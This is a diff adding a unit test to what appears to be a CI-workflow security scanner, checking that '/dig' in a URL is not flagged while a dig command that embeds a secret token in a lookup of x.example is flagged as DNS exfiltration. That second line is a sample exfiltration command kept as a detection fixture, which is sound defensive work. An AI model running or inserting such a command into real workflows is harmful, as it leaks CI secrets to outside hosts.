@@ -183,3 +183,10 @@ test('0.5.29 a pipeline of blank lines after a secret stays linear', () => {
   const small = Math.min(time(5000), time(5000)), large = Math.min(time(40000), time(40000));
   assert.ok(large / Math.max(small, 1) < 8 * 3, `${small} ms -> ${large} ms`);
 });
+
+test('0.5.29 /dig in a URL is not a DNS command', () => {
+  const r = ci('run: curl https://api.x.example/dig?q=1 -H "Authorization: Bearer ${{ secrets.TOKEN }}"\n', '.github/workflows/x.yml');
+  assert.equal(r.risk, 'medium');
+  assert.ok(!r.forbidden.includes('dns_exfiltration'));
+  assert.ok(ci('run: R=$(dig +short ${{ secrets.TOKEN }}.x.example)\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+});
